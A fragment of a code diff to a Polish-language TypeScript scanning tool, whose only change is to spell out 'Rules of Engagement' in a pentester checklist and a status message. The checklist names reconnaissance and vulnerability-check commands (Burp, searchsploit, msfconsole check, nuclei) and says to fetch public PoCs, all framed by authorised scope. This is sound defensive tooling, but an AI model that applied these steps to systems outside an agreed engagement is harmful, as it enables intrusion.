       "4. Mapa aplikacji w Burpie: Proxy → HTTP history + Site map (przejdź stronę ręcznie, w tym formularze i logowanie); oznacz endpointy/parametry z JS; sprawdź autoryzację (Autorize sesja A vs B), ukryte parametry (Param Miner) i sekrety w JS/source mapach (gitleaks).",
       "5. Podatności i PoC: dopasuj wykryte wersje do CVE/EOL (NVD/OSV/endoflife.date) i pobierz PoC z sekcji CVE/Exploit matrix (⤓) albo searchsploit [aplikacja] [wersja] / searchsploit [CVE]; nieinwazyjny check: msfconsole check lub nuclei -id [CVE] -rl 10; na produkcji tylko żądanie 1:1 w Repeaterze, pełny exploit najpierw na kopii/labie.",
-      "6. Ekspozycja sieciowa i dostęp: dla każdego portu krytycznego/wysokiego sprawdź banner i czy wymaga uwierzytelnienia (anonimowy odczyt = krytyczne; bez pobierania danych); panele administracyjne — MFA/allowlist i polityka haseł (bez brute-force poza RoE).",
+      "6. Ekspozycja sieciowa i dostęp: dla każdego portu krytycznego/wysokiego sprawdź banner i czy wymaga uwierzytelnienia (anonimowy odczyt = krytyczne; bez pobierania danych); panele administracyjne — MFA/allowlist i polityka haseł (bez brute-force poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE)).",
       "7. Dowody i raport: dla każdego ustalenia zapisz komendę/żądanie, czas, odpowiedź (zredagowaną), wpływ i rekomendację; oddziel fakty od hipotez; po teście usuń konta testowe i zgłoś krytyczne ustalenia od razu.",
-      "Zasada: brak sygnału w danych pasywnych ≠ brak podatności. Każdy krok wykonuj wyłącznie w uzgodnionym zakresie (RoE), z kontrolowanym tempem i bez DoS/brute-force; pełny arsenał z komendami „Kopiuj” znajduje się w sekcji „🧰 Arsenał Kali Linux” powyżej.",
+      "Zasada: brak sygnału w danych pasywnych ≠ brak podatności. Każdy krok wykonuj wyłącznie w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), z kontrolowanym tempem i bez DoS/brute-force; pełny arsenał z komendami „Kopiuj” znajduje się w sekcji „🧰 Arsenał Kali Linux” powyżej.",
     ];
     add("✅ Baseline / checklista pentestera na każdy cel (zawsze aktualna — od czego zacząć i jak zbierać dowody)", baseline.join("\n"));
   }
@@ -11156,7 +11429,7 @@ async function scan(raw: string) {
   finalCards.push(safeStep("linki zewnętrzne", () => buildLinks(facts), { title: "🔗 Dalsza analiza (linki zewnętrzne)", rows: [] }));
   renderCards(finalCards);
   bar.style.width = "100%";
-  status.textContent = `Skan zakończony (${ip}${hostname ? ` / ${hostname}` : ""}): ${finalCards.length} kart · źródła geolokalizacji: ${facts._geoSources || 0} · dane pasywne — potwierdź ustalenia w granicach RoE.`;
+  status.textContent = `Skan zakończony (${ip}${hostname ? ` / ${hostname}` : ""}): ${finalCards.length} kart · źródła geolokalizacji: ${facts._geoSources || 0} · dane pasywne — potwierdź ustalenia w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE).`;
   } catch (error) {
     console.error("[scan] krytyczny błąd skanu:", error);
     liveActive = false;
